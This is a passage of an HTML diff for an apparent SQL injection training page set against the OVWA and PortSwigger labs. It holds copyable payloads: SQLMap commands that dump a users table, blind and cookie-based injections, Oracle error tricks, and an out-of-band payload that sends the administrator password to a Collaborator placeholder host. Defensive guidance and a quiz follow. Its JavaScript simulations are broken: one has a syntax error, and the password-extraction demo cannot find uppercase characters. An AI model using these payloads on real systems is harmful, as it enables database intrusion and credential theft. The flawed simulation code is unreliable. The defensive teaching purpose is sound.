+<div class="cb"><div class="ct"><span class="la">Check Saved Request</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>Get-Content C:\SQLi-Lab\blind-medium.txt</pre></div>
+
+<h4 class="sm">SQLMap Detection</h4>
+<div class="cb"><div class="ct"><span class="la">Detect SQL Injection</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>python .\sqlmap.py -r "C:\SQLi-Lab\blind-medium.txt" -p id</pre></div>
+
+<h4 class="sm">SQLMap Enumeration</h4>
+<div class="cb"><div class="ct"><span class="la">Enumerate Databases</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>python .\sqlmap.py -r "C:\SQLi-Lab\blind-medium.txt" -p id --dbs</pre></div>
+<div class="cb"><div class="ct"><span class="la">Enumerate OVWA Tables</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>python .\sqlmap.py -r "C:\SQLi-Lab\blind-medium.txt" -p id -D ovwa --tables</pre></div>
+<div class="cb"><div class="ct"><span class="la">Enumerate Users Table Columns</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>python .\sqlmap.py -r "C:\SQLi-Lab\blind-medium.txt" -p id -D ovwa -T users --columns</pre></div>
+<div class="cb"><div class="ct"><span class="la">Dump Table Records</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>python .\sqlmap.py -r "C:\SQLi-Lab\blind-medium.txt" -p id -D ovwa -T users --dump</pre></div>
+
+<h4 class="sm">Cookie-Based Testing (High)</h4>
+<div class="cb"><div class="ct"><span class="la">Cookie Boolean TRUE</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>Cookie: id=1' AND '1'='1'#</pre></div>
+<div class="cb"><div class="ct"><span class="la">Cookie Boolean FALSE</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>Cookie: id=1' AND '1'='2'#</pre></div>
+<div class="cb"><div class="ct"><span class="la">Cookie Time-Based</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>Cookie: id=1' AND SLEEP(5)#</pre></div>
+
+<h4 class="sm">PortSwigger Labs</h4>
+<div class="cb"><div class="ct"><span class="la">Conditional Response TRUE</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>TrackingId=xyz' AND '1'='1</pre></div>
+<div class="cb"><div class="ct"><span class="la">Conditional Response FALSE</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>TrackingId=xyz' AND '1'='2</pre></div>
+<div class="cb"><div class="ct"><span class="la">Check Users Table</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>TrackingId=xyz' AND (SELECT 'a' FROM users LIMIT 1)='a</pre></div>
+<div class="cb"><div class="ct"><span class="la">Check Administrator</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>TrackingId=xyz' AND (SELECT 'a' FROM users WHERE username='administrator')='a</pre></div>
+<div class="cb"><div class="ct"><span class="la">Password Length Test</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>TrackingId=xyz' AND (SELECT 'a' FROM users WHERE username='administrator' AND LENGTH(password)>1)='a</pre></div>
+<div class="cb"><div class="ct"><span class="la">Character Extraction</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>TrackingId=xyz' AND (SELECT SUBSTRING(password,1,1) FROM users WHERE username='administrator')='a</pre></div>
+
+<h4 class="sm">Conditional Error (Oracle)</h4>
+<div class="cb"><div class="ct"><span class="la">Oracle Dual Test</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>TrackingId=xyz'||(SELECT '' FROM dual)||'</pre></div>
+<div class="cb"><div class="ct"><span class="la">Error Oracle TRUE</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>TrackingId=xyz'||(SELECT CASE WHEN (1=1) THEN TO_CHAR(1/0) ELSE '' END FROM dual)||'</pre></div>
+<div class="cb"><div class="ct"><span class="la">Error Oracle FALSE</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>TrackingId=xyz'||(SELECT CASE WHEN (1=2) THEN TO_CHAR(1/0) ELSE '' END FROM dual)||'</pre></div>
+<div class="cb"><div class="ct"><span class="la">Visible Error CAST</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>TrackingId=ogAZZfxtOKUELbuJ' AND 1=CAST((SELECT password FROM users LIMIT 1) AS int)--</pre></div>
+
+<h4 class="sm">Out-of-Band</h4>
+<div class="cb"><div class="ct"><span class="la">OOB Interaction (Oracle XML)</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>TrackingId=x'+UNION+SELECT+EXTRACTVALUE(xmltype('<?xml+version="1.0"+encoding="UTF-8"?><!DOCTYPE+root+[+<!ENTITY+%25+remote+SYSTEM+"http://BURP-COLLABORATOR-SUBDOMAIN/">+%25remote;]>'),'/l')+FROM+dual--</pre></div>
+<div class="cb"><div class="ct"><span class="la">OOB Data Exfiltration (Oracle)</span><button class="cpbtn" onclick="copyCode(this)">Copy</button></div><pre>TrackingId=x'+UNION+SELECT+EXTRACTVALUE(xmltype('<?xml+version="1.0"+encoding="UTF-8"?><!DOCTYPE+root+[+<!ENTITY+%25+remote+SYSTEM+"http://'||(SELECT+password+FROM+users+WHERE+username='administrator')||'.BURP-COLLABORATOR-SUBDOMAIN/">+%25remote;]>'),'/l')+FROM+dual--</pre></div>
+<!-- 13 DEFENSES -->
+<h2 class="st" id="defense">13 - Defensive Perspective</h2>
+
+<h4 class="sm">Attacker View vs Defender View</h4>
+<table class="ctbl"><tr><th>Technique</th><th>Attacker View</th><th>Defender View</th></tr>
+<tr><td>SQLi Basic</td><td>What signal/input is useful? How does the tester reason about it?</td><td>Why did the application expose this behavior? What code control prevents it?</td></tr>
+<tr><td>Blind SQLi</td><td>Can I create a Boolean oracle from page differences?</td><td>Generic error pages, input validation, parameterized queries</td></tr>
+<tr><td>Time-Based</td><td>Can response time become my signal?</td><td>Query timeouts, WAF rules, input sanitization</td></tr>
+<tr><td>Cookie-Based</td><td>Are cookies user-controlled? Do they reach SQL?</td><td>Cookie values must be validated server-side like any other input</td></tr>
+<tr><td>OOB</td><td>Can I trigger external DNS/HTTP from SQL?</td><td>Network egress filtering, disable external entity resolution</td></tr>
+<tr><td>NoSQLi</td><td>Can I inject query operators through user input?</td><td>Strict type enforcement, schema validation, safe query construction</td></tr></table>
+
+<h4 class="sm">Key Defenses</h4>
+
+<div class="ib suc"><strong>PARAMETERIZED QUERIES / PREPARED STATEMENTS</strong>The most critical defense. Separate SQL instructions from user data at the database level. User input is never concatenated into the SQL string. Instead, it is passed as a bound parameter.</div>
+
+<div class="ib suc"><strong>STRICT SERVER-SIDE VALIDATION</strong>Validate all input on the server. Never trust client-side validation alone. Check type, length, range, and format.</div>
+
+<div class="ib suc"><strong>SAFE QUERY CONSTRUCTION</strong>Use ORMs and query builders that handle parameterization automatically. Avoid string concatenation for SQL queries.</div>
+
+<div class="ib suc"><strong>LEAST-PRIVILEGED DB ACCOUNTS</strong>The application database account should only have the minimum permissions needed. Do not use root or admin accounts for web application connections.</div>
+
+<div class="ib suc"><strong>GENERIC PRODUCTION ERRORS</strong>Never expose verbose database errors in production. Use generic error messages. Log detailed errors server-side only.</div>
+
+<div class="ib suc"><strong>SECURE COOKIE/JSON/BODY HANDLING</strong>Cookies, JSON payloads, HTTP headers, and all other user-controlled input must be validated and handled safely before reaching database queries.</div>
+
+<div class="ib suc"><strong>STRICT SCHEMA/TYPE ENFORCEMENT (NoSQL)</strong>Enforce strict type checking and schema validation. Do not allow user input to be parsed as query objects or operators.</div>
+
+<div class="ib suc"><strong>NETWORK EGRESS FILTERING</strong>Prevent the database server from making arbitrary outbound DNS/HTTP requests. This blocks OOB SQL injection techniques.</div>
+
+<div class="ib suc"><strong>MONITORING AND DETECTION</strong>Implement SQL injection detection through WAF rules, query logging, anomaly detection, and rate limiting.</div>
+
+<!-- 14 KNOWLEDGE CHECK -->
+<h2 class="st" id="kcheck">14 - Knowledge Check</h2>
+
+<div class="kb" onclick="this.classList.toggle('open')"><div class="kb-q">Why does 1=1 help prove Boolean SQL injection?</div><div class="kb-a"><p><code>1=1</code> is always TRUE. When injected into a WHERE clause with OR, it causes the condition to evaluate true for all rows. Comparing the application response with and without this TRUE condition establishes a Boolean oracle: the attacker can see whether their injected condition evaluated to TRUE or FALSE.</p></div></div>
+
+<div class="kb" onclick="this.classList.toggle('open')"><div class="kb-q">Why can an application still be vulnerable if it hides SQL errors?</div><div class="kb-a"><p>Hiding errors does not fix the underlying injection. Blind SQL injection techniques (Boolean-based, time-based, OOB) can still extract data without ever seeing an error message. The vulnerability exists in the query construction, not in whether errors are displayed.</p></div></div>
+
+<div class="kb" onclick="this.classList.toggle('open')"><div class="kb-q">What is an oracle in blind SQL injection?</div><div class="kb-a"><p>An oracle is any observable signal that tells the attacker whether their injected condition evaluated to TRUE or FALSE. This can be page content differences ("Welcome back"), HTTP status codes (200 vs 500), response timing, or external DNS/HTTP interactions.</p></div></div>
+
+<div class="kb" onclick="this.classList.toggle('open')"><div class="kb-q">Why is SLEEP useful when output is hidden?</div><div class="kb-a"><p>When the application does not display query results or change page content based on conditions, SLEEP() creates a measurable time delay. If the injected condition is TRUE, the database waits for the specified seconds before responding. This timing difference becomes the attacker's signal.</p></div></div>
+
+<div class="kb" onclick="this.classList.toggle('open')"><div class="kb-q">Why did Blind High require inspecting the cookie?</div><div class="kb-a"><p>At High level, OVWA changed the input flow. The user ID was first submitted via POST, then stored as a cookie (<code>Set-Cookie: id=1</code>). The actual SQL query read the id value from the cookie, not the POST body. The attacker had to identify where the user-controlled value actually reached the vulnerable SQL query.</p></div></div>
+
+<div class="kb" onclick="this.classList.toggle('open')"><div class="kb-q">What does -r mean in SQLMap?</div><div class="kb-a"><p><code>-r</code> tells SQLMap to read a complete HTTP request from a file. This is useful when the vulnerable parameter is in a POST body, cookie, or other non-GET location. SQLMap reproduces the exact request and modifies the target parameter for testing.</p></div></div>
+
+<div class="kb" onclick="this.classList.toggle('open')"><div class="kb-q">What is the difference between --dbs and --tables?</div><div class="kb-a"><p><code>--dbs</code> enumerates the names of all databases the current user can access. <code>-D ovwa --tables</code> selects a specific database (ovwa) and lists the tables within it. The progression is: databases &#8594; tables &#8594; columns &#8594; records.</p></div></div>
+
+<div class="kb" onclick="this.classList.toggle('open')"><div class="kb-q">Why can CAST errors disclose data?</div><div class="kb-a"><p>When the application displays verbose database errors, forcing an invalid type conversion (e.g., CAST("administrator" AS int)) causes the database to return an error message that includes the value it could not convert. The error effectively leaks the database content.</p></div></div>
+
+<div class="kb" onclick="this.classList.toggle('open')"><div class="kb-q">Why does OOB SQLi use another communication channel?</div><div class="kb-a"><p>When the application does not display query results, does not change page content based on conditions, does not show errors, and timing is unreliable (e.g., asynchronous queries), the attacker forces the database to make an external DNS or HTTP request to a server they control. This external interaction serves as the observable signal.</p></div></div>
+
+<div class="kb" onclick="this.classList.toggle('open')"><div class="kb-q">What is the difference between OOB interaction and OOB exfiltration?</div><div class="kb-a"><p>OOB interaction proves that SQL execution can trigger an external request (Collaborator receives a DNS/HTTP hit). OOB exfiltration goes further: the database secret is concatenated into the hostname of the external request (e.g., <code>secret123.collaborator-domain</code>), so the secret itself appears in the DNS query that Collaborator observes.</p></div></div>
+
+<div class="kb" onclick="this.classList.toggle('open')"><div class="kb-q">Why does using NoSQL not automatically prevent injection?</div><div class="kb-a"><p>NoSQL changes the query language and data model, but the fundamental problem remains: if user input influences query structure or operators instead of remaining as data, injection occurs. The trust-boundary failure is the same as SQL injection - attacker-controlled data becomes query logic.</p></div></div>
+
+</div><!-- end .content -->
+
+<!-- SIMULATION: SQLMap Workflow -->
+<div class="content">
+<div class="sc"><div class="sc-h"><h4>Simulation - SQLMap Workflow</h4></div>
+<div class="sc-b">
+<div class="sf" id="sqlmapFlow" style="flex-direction:column;gap:8px">
+<div class="sn2" style="cursor:pointer" onclick="showSmStage(0)">1. Captured Burp Request</div>
+<div class="sn2" style="cursor:pointer" onclick="showSmStage(1)">2. -r request.txt (Load)</div>
+<div class="sn2" style="cursor:pointer" onclick="showSmStage(2)">3. -p id (Target parameter)</div>
+<div class="sn2" style="cursor:pointer" onclick="showSmStage(3)">4. Injection Detection</div>
+<div class="sn2" style="cursor:pointer" onclick="showSmStage(4)">5. --dbs (Enumerate databases)</div>
+<div class="sn2" style="cursor:pointer" onclick="showSmStage(5)">6. -D ovwa --tables (Enumerate tables)</div>
+<div class="sn2" style="cursor:pointer" onclick="showSmStage(6)">7. -D ovwa -T users --columns (Table structure)</div>
+<div class="sn2" style="cursor:pointer" onclick="showSmStage(7)">8. --dump (Retrieve records)</div>
+</div>
+<div class="so" id="sqlmapOut" style="margin-top:12px">Click any stage to see what SQLMap knows and what it is trying to learn next...</div>
+</div></div>
+</div>
+
+<!-- Close main and body -->
+</main>
+
+<button class="bt" id="backTop" onclick="window.scrollTo({top:0,behavior:'smooth'})" aria-label="Back to top">&#8593;</button>
+<script>
+// Copy code
+function copyCode(btn){
+  var pre=btn.closest('.cb').querySelector('pre');
+  var txt=pre.innerText||pre.textContent;
+  navigator.clipboard.writeText(txt).then(function(){
+    btn.textContent='Copied!';btn.classList.add('cpd');
+    setTimeout(function(){btn.textContent='Copy';btn.classList.remove('cpd')},2000);
+  });
+}
+
+// Sidebar nav active
+var sections=document.querySelectorAll('[id]');
+var navLinks=document.querySelectorAll('.nav-list a');
+window.addEventListener('scroll',function(){
+  var scrollPos=window.scrollY+80;
+  sections.forEach(function(sec){
+    if(sec.offsetTop<=scrollPos&&sec.offsetTop+sec.offsetHeight>scrollPos){
+      navLinks.forEach(function(a){a.classList.remove('active')});
+      var link=document.querySelector('.nav-list a[href="#'+sec.id+'"]');
+      if(link)link.classList.add('active');
+    }
+  });
+  var prog=document.documentElement.scrollHeight-window.innerHeight;
+  var pct=(window.scrollY/prog)*100;
+  document.getElementById('progressBar').style.width=pct+'%';
+  document.getElementById('backTop').style.display=window.scrollY>400?'flex':'none';
+});
+
+// Hamburger
+document.getElementById('hamburger').addEventListener('click',function(){
+  document.getElementById('sidebar').classList.toggle('open');
+});
+document.querySelectorAll('.nav-list a').forEach(function(a){
+  a.addEventListener('click',function(){document.getElementById('sidebar').classList.remove('open')});
+});
+
+// Search
+document.getElementById('navSearch').addEventListener('input',function(e){
+  var q=e.target.value.toLowerCase();
+  document.querySelectorAll('.nav-list li').forEach(function(li){
+    if(li.classList.contains('nav-section')){li.style.display='';return}
+    var a=li.querySelector('a');
+    li.style.display=(a&&a.textContent.toLowerCase().indexOf(q)>-1)?'':'none';
+  });
+});
+
+// Simulation 1: SQL Query Builder
+function runQB(){
+  var mode=document.getElementById('qbPayload').value;
+  var out=document.getElementById('qbOutput');
+  var exp=document.getElementById('qbExp');
+  if(mode==='normal'){
+    out.textContent="SELECT first_name, last_name\nFROM users\nWHERE user_id = '1';";
+    exp.textContent='The database executes a simple WHERE clause looking for user_id = 1. Nothing malicious.';
+  }else if(mode==='sqli1'){
+    out.textContent="SELECT first_name, last_name\nFROM users\nWHERE user_id = '1' OR '1'='1' # ...';";
+    exp.innerHTML='<strong style="color:var(--red)">QUERY STRUCTURE CHANGED</strong>\nWHERE clause now: user_id = \'1\' OR \'1\'=\'1\'\nSince \'1\'=\'1\' is always TRUE, all rows match.\nResult: ALL users returned instead of just user 1.';
+  }else{
+    out.textContent="SELECT first_name, last_name\nFROM users\nWHERE user_id = ''\n\nUNION\n\nSELECT user, password\nFROM users;";
+    exp.innerHTML='<strong style="color:var(--red)">MAJOR ESCALATION</strong>\nAttacker appended a second SELECT statement.\nOriginal query + Attacker query execute together.\nResult: Original data + usernames + passwords exposed.';
+  }
+}
+
+// Simulation 2: Boolean Blind Oracle
+function simBool(type){
+  var out=document.getElementById('boolOut');
+  var flow=document.getElementById('boolFlow');
+  var res=document.getElementById('boolRes');
+  var resp=document.getElementById('boolResp');
+  flow.style.display='flex';
+  if(type==='true'){
+    res.textContent='TRUE';res.className='sn2 hi';
+    resp.textContent='"User ID exists in the database."';
+    out.textContent='Payload: 111\' OR 1=1-- -\n\nCondition: 1=1 is always TRUE\nDatabase evaluates: TRUE\nApplication response: "User ID exists in the database."\n\nThis is the Boolean oracle at work.';
+  }else{
+    res.textContent='FALSE';res.className='sn2 dn';
+    resp.textContent='"User ID is MISSING from the database."';
+    out.textContent='Payload: 111\' OR 1=2-- -\n\nCondition: 1=2 is always FALSE\nDatabase evaluates: FALSE\nApplication response: "User ID is MISSING from the database."\n\nComparing TRUE vs FALSE responses = oracle.';
+  }
+}
+
+// Simulation 3: Time-Based Blind
+var timeTimer=null;
+function simTime(type){
+  var out=document.getElementById('timeOut');
+  var fill=document.getElementById('timerFill');
+  var disp=document.getElementById('timerDisp');
+  if(timeTimer)clearTimeout(timeTimer);
+  fill.style.width='0';disp.style.display='block';
+  if(type==='normal'){
+    out.textContent='Sending request with id=1...\n\nResponse received instantly.\n\nNormal request: fast response.\nDatabase looked up user_id = 1 and returned immediately.';
+    disp.textContent='0.1s';disp.style.color='var(--green)';fill.style.width='2%';fill.style.background='var(--green)';
+  }else{
+    out.textContent='Sending request with: 1\' AND SLEEP(5)#\n\nDatabase is evaluating SLEEP(5)...';
+    disp.textContent='0.0s';disp.style.color='var(--amber)';fill.style.background='var(--amber)';
+    var elapsed=0;
+    var iv=setInterval(function(){
+      elapsed+=0.1;
+      disp.textContent=elapsed.toFixed(1)+'s';
+      fill.style.width=(elapsed/5*100)+'%';
+      if(elapsed>=5){
+        clearInterval(iv);
+        out.textContent+='Response received after ~5 second delay.\n\nThe delay is the signal.\nEven though the page shows "MISSING", the 5-second delay proves the database evaluated the SLEEP(5) expression.\n\nTime-based blind SQLi confirmed.';
+        disp.textContent='5.0s';disp.style.color='var(--red)';
+      }
+    },100);
+    timeTimer=setTimeout(function{clearInterval(iv)},6000);
+  }
+}
+
+// Simulation: Conditional Error Oracle
+function simCondErr(type){
+  var out=document.getElementById('condErrOut');
+  var flow=document.getElementById('condErrFlow');
+  var calc=document.getElementById('ceCalc');
+  var db=document.getElementById('ceDb');
+  var http=document.getElementById('ceHttp');
+  flow.style.display='flex';
+  if(type==='true'){
+    calc.textContent='1/0';calc.className='sn2 dn';
+    db.textContent='Database error';db.className='sn2 dn';
+    http.textContent='HTTP 500';http.className='sn2 dn';
+    out.textContent='Payload:\nCASE WHEN (1=1) THEN TO_CHAR(1/0) ELSE \'\' END\n\nCondition: 1=1 is TRUE\nBranch: THEN 1/0\nDatabase: division by zero error\nHTTP Response: 500 Internal Server Error\n\nTRUE condition produces an error = our oracle signal.';
+  }else{
+    calc.textContent="''";calc.className='sn2';
+    db.textContent='No database error';db.className='sn2';
+    http.textContent='HTTP 200';http.className='sn2';
+    out.textContent='Payload:\nCASE WHEN (1=2) THEN TO_CHAR(1/0) ELSE \'\' END\n\nCondition: 1=2 is FALSE\nBranch: ELSE \'\'\nDatabase: returns empty string, no error\nHTTP Response: 200 OK\n\nFALSE condition produces normal response.\nSame Boolean inference principle, different observable signal.';
+  }
+}
+
+// Simulation: SQLMap Workflow
+var smStages=[
+  {k:'Captured Burp Request',v:'What SQLMap knows: The complete HTTP request including method, host, cookies, headers, and POST body.\n\nWhat it learns next: Which parameter to test for injection.\n\nWhy this option: SQLMap needs the exact HTTP request to reproduce the interaction.'},
+  {k:'-r request.txt',v:'What SQLMap knows: The HTTP request file has been loaded.\n\nWhat it learns next: Which parameters exist in the request that could be injectable.\n\nWhy -r: Instead of manually specifying URL/parameters, SQLMap reads the complete Burp-captured request including cookies, headers, and body.'},
+  {k:'-p id',v:'What SQLMap knows: The request contains an "id" parameter in the POST body.\n\nWhat it learns next: Specifically test the id parameter for SQL injection.\n\nWhy -p: Focuses SQLMap on a specific parameter instead of testing all parameters in the request.'},
+  {k:'Injection Detection',v:'What SQLMap knows: Testing id with various Boolean and time-based payloads.\n\nWhat it learns next: The parameter is vulnerable to boolean-based blind AND time-based blind SQLi. Backend DBMS is MySQL/MariaDB.\n\nWhy this matters: Confirms the injection exists before enumeration.'},
+  {k:'--dbs',v:'What SQLMap knows: SQL injection confirmed on id parameter.\n\nWhat it learns next: List all databases the current DB user can access.\n\nResult: information_schema, ovwa\n\nWhy --dbs: First step in enumeration. Identify the target application database.'},
+  {k:'-D ovwa --tables',v:'What SQLMap knows: Target database is "ovwa".\n\nWhat it learns next: List all tables within the ovwa database.\n\nResult: guestbook, users\n\nWhy --tables: Second step. Identify which tables contain interesting data.'},
+  {k:'-T users --columns',v:'What SQLMap knows: Target table is "users".\n\nWhat it learns next: Discover the column structure of the users table.\n\nResult: 8 columns including user_id, user, password, first_name...\n\nWhy --columns: Third step. Understand the table schema before dumping data.'},
+  {k:'--dump',v:'What SQLMap knows: Full table structure including column names.\n\nWhat it learns next: Retrieve all records from the users table.\n\nResult: 5 user records with usernames and password hashes.\n\nWhy --dump: Final step. Extract the actual data. In blind SQLi, this is done through repeated Boolean/Timing oracle interactions.'}
+];
+function showSmStage(i){
+  var s=smStages[i];
+  var nodes=document.querySelectorAll('#sqlmapFlow .sn2');
+  nodes.forEach(function(n,j){n.className='sn2'+(j===i?' hi':'')});
+  document.getElementById('sqlmapOut').textContent=s.v;
+}
+
+// Simulation: Character Extraction
+var targetPw='k7Hj9mP2xQ4nR8bT5vY1';
+function simCharExtract(){
+  var grid=document.getElementById('pwGrid1');
+  var out=document.getElementById('charOut');
+  var cells=grid.querySelectorAll('.pw-c');
+  out.textContent='Starting character extraction...\nTarget password length: 20 characters\n\n';
+  var idx=0;
+  var chars='abcdefghijklmnopqrstuvwxyz0123456789';
+  function testChar(){
+    if(idx>=20){
+      out.textContent+='\nPassword recovered: '+targetPw+'\n\nLog in as: administrator / '+targetPw;
+      return;
+    }
+    var cidx=0;
+    function tryNext(){
+      if(cidx>=chars.length){idx++;setTimeout(testChar,80);return}
+      var ch=chars[cidx];
+      cells[idx].textContent=ch;
+      cells[idx].className='pw-c tst';
+      if(ch===targetPw[idx]){
+        cells[idx].className='pw-c fnd';
+        out.textContent+='Position '+(idx+1)+': SUBSTRING(password,'+(idx+1)+',1) = \''+ch+'\' -> TRUE (Welcome back)\n';
+        idx++;
+        setTimeout(testChar,200);
+      }else{
+        out.textContent+='Position '+(idx+1)+': SUBSTRING(password,'+(idx+1)+',1) = \''+ch+'\' -> FALSE\n';
+        cidx++;
+        setTimeout(tryNext,30);
+      }
+    }
+    tryNext();
+  }
+  testChar();
+}
+</script>
+</body>
+</html>
